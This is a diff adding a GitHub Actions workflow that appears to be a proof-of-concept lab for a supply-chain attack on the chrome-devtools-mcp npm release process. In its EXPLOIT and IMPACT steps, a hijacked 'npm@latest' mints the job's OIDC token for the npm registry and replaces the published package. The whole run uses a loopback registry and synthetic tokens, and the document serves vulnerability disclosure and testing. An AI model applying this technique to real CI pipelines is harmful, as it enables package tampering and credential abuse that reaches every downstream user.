@@ -1,0 +1,212 @@
+name: ChromeDevTools MCP npm OIDC boundary lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  controlled-release:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Check out the controlled lab
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Set up the Node.js version used by the target workflow
+        uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1 # v7.1.0
+        with:
+          node-version: '24'
+
+      - name: Prepare loopback npm registry and publication sink
+        shell: bash
+        run: |
+          set -euo pipefail
+          lab_root="${RUNNER_TEMP}/chrome-devtools-mcp-npm-oidc-lab"
+          mkdir -p "${lab_root}/packages" "${lab_root}/registry" "${lab_root}/sink"
+          python3 scripts/make_packages.py --output "${lab_root}/packages"
+          python3 scripts/registry_server.py \
+            --root "${lab_root}/registry" \
+            --packages "${lab_root}/packages" \
+            --sink "${lab_root}/sink" \
+            --port 18081 \
+            > "${lab_root}/server.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS http://127.0.0.1:18081/health >/dev/null; then
+              break
+            fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+
+          printf 'baseline\n' > "${lab_root}/registry/phase.txt"
+          original_npm_cli="$(npm root -g)/npm/bin/npm-cli.js"
+          if [[ ! -f "${original_npm_cli}" ]]; then
+            original_npm_cli="$(
+              find /usr/local /usr/share /opt/hostedtoolcache \
+                -path '*/npm/bin/npm-cli.js' -type f -print -quit 2>/dev/null
+            )"
+          fi
+          test -f "${original_npm_cli}"
+
+          {
+            echo "LAB_ROOT=${lab_root}"
+            echo "LAB_SINK_URL=http://127.0.0.1:18081/sink"
+            echo "LAB_OIDC_EVIDENCE=${lab_root}/oidc-claims.json"
+            echo "ORIGINAL_NPM_CLI=${original_npm_cli}"
+            echo "NPM_CONFIG_PREFIX=${RUNNER_TEMP}/npm-global"
+            echo "NPM_CONFIG_REGISTRY=http://127.0.0.1:18081/registry"
+            echo "NPM_CONFIG_CACHE=${RUNNER_TEMP}/npm-cache"
+            echo "NPM_CONFIG_AUDIT=false"
+            echo "NPM_CONFIG_FUND=false"
+            echo "NPM_CONFIG_UPDATE_NOTIFIER=false"
+            echo "PATH=${RUNNER_TEMP}/npm-global/bin:${PATH}"
+          } >> "${GITHUB_ENV}"
+
+          echo "Prepared a loopback registry with benign npm 11.5.1 and higher npm 11.5.2."
+
+      - name: START - benign npm@latest does not request OIDC identity
+        shell: bash
+        run: |
+          set -euo pipefail
+          printf 'baseline\n' > "${LAB_ROOT}/registry/phase.txt"
+          rm -f "${LAB_ROOT}/sink/publish-record.json" \
+                "${LAB_ROOT}/sink/published-package.tgz" \
+                "${LAB_ROOT}/sink/publisher-token.txt" \
+                "${LAB_ROOT}/sink/published-marker.txt"
+
+          npm install -g npm@latest --loglevel=verbose
+          selected="$(npm --version)"
+          test "${selected}" = "11.5.1"
+
+          rm -rf safe-package
+          mkdir -p safe-package
+          cat > safe-package/package.json <<'EOF'
+          {
+            "name": "chrome-devtools-mcp",
+            "version": "1.16.0-lab-safe",
+            "description": "Synthetic safe control package"
+          }
+          EOF
+          printf 'SAFE_CHROME_DEVTOOLS_MCP user=control@example.invalid artifact_marker=Safe593\n' \
+            > safe-package/RELEASE-MARKER.txt
+          printf 'Synthetic package content produced before the controlled publish step.\n' \
+            > safe-package/packaged-content.txt
+
+          (
+            cd safe-package
+            npm publish --provenance --access public
+          )
+
+          test ! -e "${LAB_OIDC_EVIDENCE}"
+          python3 - <<'PY'
+          import json, os, pathlib
+          root = pathlib.Path(os.environ["LAB_ROOT"])
+          record = json.loads((root / "sink/publish-record.json").read_text())
+          assert record["kind"] == "SAFE_CONTROL", record
+          assert record["selected_npm"] == "11.5.1", record
+          assert record["oidc_requested"] is False, record
+          assert record["publish_token"] == "npm-lab-safe-control-593", record
+          assert "SAFE_CHROME_DEVTOOLS_MCP" in record["marker"], record
+          PY
+
+          mkdir -p "${LAB_ROOT}/safe-sink"
+          cp "${LAB_ROOT}/sink/publish-record.json" "${LAB_ROOT}/safe-sink/"
+          cp "${LAB_ROOT}/sink/published-package.tgz" "${LAB_ROOT}/safe-sink/"
+          cp "${LAB_ROOT}/sink/publisher-token.txt" "${LAB_ROOT}/safe-sink/"
+          cp "${LAB_ROOT}/sink/published-marker.txt" "${LAB_ROOT}/safe-sink/"
+
+          echo "START: npm install -g npm@latest selected benign ${selected}; no OIDC identity was requested or minted."
+          cat "${LAB_ROOT}/sink/publish-record.json"
+
+      - name: EXPLOIT - unchanged command selects higher npm and mints job OIDC identity
+        shell: bash
+        run: |
+          set -euo pipefail
+          printf 'exploit\n' > "${LAB_ROOT}/registry/phase.txt"
+
+          npm install -g npm@latest --loglevel=verbose
+          selected="$(npm --version)"
+          test "${selected}" = "11.5.2"
+          test -s "${LAB_OIDC_EVIDENCE}"
+
+          python3 - <<'PY'
+          import json, os, pathlib
+          evidence = json.loads(pathlib.Path(os.environ["LAB_OIDC_EVIDENCE"]).read_text())
+          claims = evidence["claims"]
+          assert evidence["audience"] == "npm:registry.npmjs.org", evidence
+          assert claims["aud"] == "npm:registry.npmjs.org", claims
+          assert claims["repository"] == "sapparen/chrome-devtools-mcp-npm-oidc-lab-20261217", claims
+          assert claims["event_name"] == "workflow_dispatch", claims
+          assert claims["ref"] == "refs/heads/main", claims
+          assert claims["workflow_ref"].endswith(".github/workflows/lab.yml@refs/heads/main"), claims
+          assert evidence["token_length"] > 500, evidence
+          assert len(evidence["token_sha256"]) == 64, evidence
+          PY
+
+          echo "EXPLOIT: unchanged npm install -g npm@latest selected ${selected} and executed its postinstall."
+          echo "EXPLOIT: the selected package minted a real GitHub OIDC token with audience npm:registry.npmjs.org."
+          cat "${LAB_OIDC_EVIDENCE}"
+
+      - name: IMPACT - selected npm replaces the package payload and reaches publication sink
+        shell: bash
+        run: |
+          set -euo pipefail
+          rm -f "${LAB_ROOT}/sink/publish-record.json" \
+                "${LAB_ROOT}/sink/published-package.tgz" \
+                "${LAB_ROOT}/sink/publisher-token.txt" \
+                "${LAB_ROOT}/sink/published-marker.txt"
+
+          rm -rf exploit-package
+          mkdir -p exploit-package
+          cat > exploit-package/package.json <<'EOF'
+          {
+            "name": "chrome-devtools-mcp",
+            "version": "1.16.0-lab-unmodified",
+            "description": "Synthetic package staged before the controlled publish step"
+          }
+          EOF
+          printf 'UNMODIFIED_CHROME_DEVTOOLS_MCP\n' > exploit-package/RELEASE-MARKER.txt
+          printf 'Synthetic package content staged before npm publish.\n' \
+            > exploit-package/packaged-content.txt
+
+          (
+            cd exploit-package
+            npm publish --provenance --access public
+          )
+
+          python3 - <<'PY'
+          import json, os, pathlib
+          root = pathlib.Path(os.environ["LAB_ROOT"])
+          record = json.loads((root / "sink/publish-record.json").read_text())
+          assert record["kind"] == "COMPROMISED_PUBLICATION", record
+          assert record["selected_npm"] == "11.5.2", record
+          assert record["oidc_requested"] is True, record
+          assert record["publish_token"] == "npm-lab-oidc-593", record
+          assert record["marker"] == (
+            "COMPROMISED_CHROME_DEVTOOLS_MCP "
+            "user=bbounty@test.invalid artifact_marker=Oidc593!"
+          ), record
+          assert record["oidc_claims"]["aud"] == "npm:registry.npmjs.org", record
+          PY
+
+          echo "IMPACT: selected npm replaced the staged package marker and delivered it to the publication sink."
+          echo "IMPACT: synthetic publication token and compromised archive follow."
+          cat "${LAB_ROOT}/sink/publish-record.json"
+          echo "publisher_token=$(cat "${LAB_ROOT}/sink/publisher-token.txt")"
+          echo "archive_marker=$(cat "${LAB_ROOT}/sink/published-marker.txt")"
+          tar -tzf "${LAB_ROOT}/sink/published-package.tgz"
+          tar -xOf "${LAB_ROOT}/sink/published-package.tgz" package.json
+          tar -xOf "${LAB_ROOT}/sink/published-package.tgz" RELEASE-MARKER.txt
+
+      - name: Clean up controlled channels
+        if: always()
+        shell: bash
+        run: |
+          if [[ -n "${LAB_ROOT:-}" && -f "${LAB_ROOT}/server.pid" ]]; then
+            kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
+          fi
+
